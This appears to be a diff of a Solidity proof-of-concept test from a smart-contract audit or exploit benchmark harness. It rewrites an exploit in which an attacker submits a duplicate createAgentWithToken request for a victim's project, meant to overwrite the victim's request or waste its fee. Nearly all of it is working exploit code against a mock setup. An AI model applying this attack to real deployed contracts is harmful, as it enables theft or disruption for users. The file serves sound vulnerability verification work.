@@ -1,73 +1,54 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
+
 import "./ExhibitHarness.sol";
 
-contract AtomicCaller_205_L12_r1 {
-    BlueprintV5 public bp;
-    MockERC20 public token;
-
-    constructor(BlueprintV5 _bp, MockERC20 _token) {
-        bp = _bp;
-        token = _token;
-    }
-
-    function approve(address spender, uint256 amount) external {
-        token.approve(spender, amount);
-    }
-
-    function doubleCall(bytes32 pid, string memory prop, string memory url1, string memory url2, address tok)
-        external
-        returns (bool firstOk, bool secondOk)
-    {
-        (firstOk,) = address(bp).call(
-            abi.encodeWithSignature(
-                "createAgentWithToken(bytes32,string,address,string,address)",
-                pid,
-                prop,
-                address(0),
-                url1,
-                tok
-            )
-        );
-        (secondOk,) = address(bp).call(
-            abi.encodeWithSignature(
-                "createAgentWithToken(bytes32,string,address,string,address)",
-                pid,
-                prop,
-                address(0),
-                url2,
-                tok
-            )
-        );
-    }
-}
-
 contract Exploit_205_L12_r1 is ExhibitHarness {
+    address internal constant VICTIM = address(0xB0B);
+    address internal constant ATTACKER = address(0xBAD);
+
+    string internal constant PROPOSAL = "base64Proposal";
+    string internal constant URL1 = "https://example.com/1";
+    string internal constant URL2 = "https://example.com/2";
+
+    function _setupDustFee() private {
+        blueprint.addPaymentAddress(address(mockToken));
+        blueprint.setCreateAgentTokenCost(address(mockToken), 1); // dust fee
+
+        mockToken.mint(VICTIM, 1000);
+        vm.prank(VICTIM);
+        mockToken.approve(address(blueprint), type(uint256).max);
+    }
+
     function exploit() internal override {
         _impact("token_decimals", 18);
+        _impact("cond_admin_action", 1);
         _impact("cond_specific_timing", 1);
 
-        blueprint.addPaymentAddress(address(mockToken));
-        blueprint.setCreateAgentTokenCost(address(mockToken), 100);
-
-        AtomicCaller_205_L12_r1 caller = new AtomicCaller_205_L12_r1(blueprint, mockToken);
-        mockToken.mint(address(caller), 1000);
-        caller.approve(address(blueprint), 1000);
-
-        _attacker(address(caller));
+        _victim(VICTIM);
+        _attacker(ATTACKER);
         _protocol(address(blueprint));
+        _measureToken(address(mockToken));
 
-        bytes32 pid = keccak256("atomic-project");
-        uint256 balBefore = mockToken.balanceOf(address(caller));
+        _setupDustFee();
 
-        (bool firstOk, bool secondOk) = caller.doubleCall(
-            pid, "base64Proposal", "https://server1", "https://server2", address(mockToken)
+        vm.prank(VICTIM);
+        bytes32 req1 = blueprint.createAgentWithToken(
+            projectId, PROPOSAL, address(0), URL1, address(mockToken)
         );
+        assertTrue(req1 != bytes32(0), "first request failed");
 
-        uint256 balAfter = mockToken.balanceOf(address(caller));
+        vm.prank(ATTACKER);
+        bool secondOk;
+        try blueprint.createAgentWithToken(
+            projectId, PROPOSAL, address(0), URL2, address(mockToken)
+        ) returns (bytes32) {
+            secondOk = true;
+        } catch {
+            secondOk = false;
+        }
 
-        assertTrue(firstOk, "first request failed");
-        assertTrue(secondOk, "second request did not overwrite - vulnerability absent");
-        assertTrue(balBefore - balAfter == 200, "expected two fees paid for two requests");
+        // Claimed overwrite/lost-request outcome requires the duplicate call to succeed.
+        assertTrue(secondOk, "duplicate request blocked; no overwrite or fee loss");
     }
 }
